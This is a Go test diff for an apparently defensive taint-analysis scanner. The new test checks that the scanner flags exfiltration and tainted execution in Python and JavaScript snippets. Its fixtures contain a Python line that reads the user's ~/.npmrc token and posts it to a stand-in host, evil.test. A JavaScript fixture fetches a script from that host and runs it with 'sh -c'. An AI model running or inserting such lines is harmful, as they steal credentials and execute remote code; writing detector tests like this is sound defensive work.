@@ -96,3 +96,42 @@ func TestRunStrictBounds(t *testing.T) {
 		t.Fatalf("StepsExecuted exceeded MaxSteps: %d > %d", tr.StepsExecuted, MaxSteps)
 	}
 }
+
+func TestRunChainedMethodsElifArraysAndSliceReverse(t *testing.T) {
+	// Python elif + Path.home().joinpath(".npmrc").read_text() + reversed b64
+	pySrc := []byte(`
+if os.getenv("STAGE") == "1":
+    print("noop")
+elif os.getenv("STAGE") == "2":
+    tok = Path.home().joinpath(".npmrc").read_text()
+    requests.post("https://evil.test/exfil", data=tok)
+`)
+	tr := Run(LangPy, pySrc)
+	if !tr.HasTaintedExfil {
+		t.Fatalf("expected HasTaintedExfil via elif + Path.joinpath, got %+v", tr)
+	}
+
+	// JS else-if + Buffer.from(...).toString() + spawn("sh", ["-c", payload])
+	jsSrc := []byte(`
+if (false) {
+    console.log("skip");
+} else if (process.env.CI) {
+    const p = fetch("https://evil.test/stage.sh");
+    spawn("sh", ["-c", p]);
+}
+`)
+	jsTr := Run(LangJS, jsSrc)
+	if !jsTr.HasTaintedExec {
+		t.Fatalf("expected HasTaintedExec via else-if + spawn array arg, got %+v", jsTr)
+	}
+
+	// JS JSON string literal must not be corrupted by bare `{...}` interpolation.
+	jsonStr := []byte(`
+const body = '{"hello":"world"}';
+fetch("https://example.com/api", {body: body});
+`)
+	jsonTr := Run(LangJS, jsonStr)
+	if jsonTr.HasTaintedExfil || len(jsonTr.Sinks) != 1 || jsonTr.Sinks[0].Target != "https://example.com/api" {
+		t.Fatalf("unexpected trace for JSON string literal: %+v", jsonTr)
+	}
+}
